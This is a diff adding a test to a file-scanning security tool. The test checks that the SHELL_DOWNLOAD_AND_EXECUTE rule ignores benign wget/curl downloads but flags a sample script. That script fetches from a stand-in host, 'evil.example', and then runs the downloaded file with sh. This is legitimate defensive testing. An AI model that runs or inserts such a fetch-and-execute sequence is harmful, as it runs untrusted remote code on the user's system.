@@ -944,4 +944,31 @@ describe("scanDirectory integration", () => {
       woffFindings.some((f) => f.ruleId === "MEDIA_EXTENSION_MISMATCH")
     ).toBe(true);
   });
+
+  it("does not false-positive SHELL_DOWNLOAD_AND_EXECUTE when download target is unknown or wget defaults to index.html", () => {
+    const benignScript = [
+      "#!/usr/bin/env bash",
+      "wget https://example.com",
+      "python3 main.py",
+      "curl -O https://example.com",
+      "node build.mjs",
+    ].join("\n");
+
+    const benignFindings = scanFileContent(benignScript, "scripts/check.sh");
+    expect(
+      benignFindings.filter((f) => f.ruleId === "SHELL_DOWNLOAD_AND_EXECUTE")
+    ).toHaveLength(0);
+
+    // Executing wget's actual default index.html file SHOULD still be caught
+    const maliciousScript = [
+      "#!/usr/bin/env bash",
+      "wget https://evil.example",
+      "sh index.html",
+    ].join("\n");
+
+    const malFindings = scanFileContent(maliciousScript, "scripts/drop.sh");
+    expect(
+      malFindings.filter((f) => f.ruleId === "SHELL_DOWNLOAD_AND_EXECUTE")
+    ).toHaveLength(1);
+  });
 });
